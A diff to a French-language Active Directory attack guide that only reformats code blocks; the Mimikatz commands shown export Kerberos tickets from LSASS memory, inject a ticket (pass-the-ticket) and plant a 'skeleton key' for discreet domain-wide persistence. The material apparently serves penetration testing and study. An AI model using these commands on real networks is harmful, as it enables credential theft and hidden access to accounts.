@@ -411,18 +411,18 @@ Référence : [HackTricks : Pass the Ticket](https://hacktricks.wiki/en/windows-
 
 **Étape préalable - extraction des tickets depuis LSASS (Mimikatz) :**
 
-```bash
+```mimikatz prompt="mimikatz #"
 # Exporter tous les tickets de la session courante en fichiers .kirbi
-mimikatz # sekurlsa::tickets /export
+sekurlsa::tickets /export
 
 # Lister les tickets en mémoire sans les exporter
-mimikatz # sekurlsa::tickets
+sekurlsa::tickets
 ```
 
 **Injection d'un ticket .kirbi - Mimikatz :**
 
-```bash
-mimikatz # kerberos::ptt ticket.kirbi
+```mimikatz prompt="mimikatz #"
+kerberos::ptt ticket.kirbi
 ```
 
 **Injection d'un ticket .kirbi - Rubeus :**
@@ -674,9 +674,9 @@ Contrairement aux techniques précédentes, ce n'est pas une attaque du protocol
 
 **Exploitation :**
 
-```bash
-mimikatz # privilege::debug
-mimikatz # misc::skeleton
+```mimikatz prompt="mimikatz #"
+privilege::debug
+misc::skeleton
 ```
 
 **Impact :** authentification possible en tant que n'importe quel compte du domaine avec le mot de passe maître, sans jamais invalider les mots de passe réels, ce qui rend cette persistance particulièrement discrète tant qu'elle n'est pas activement recherchée.
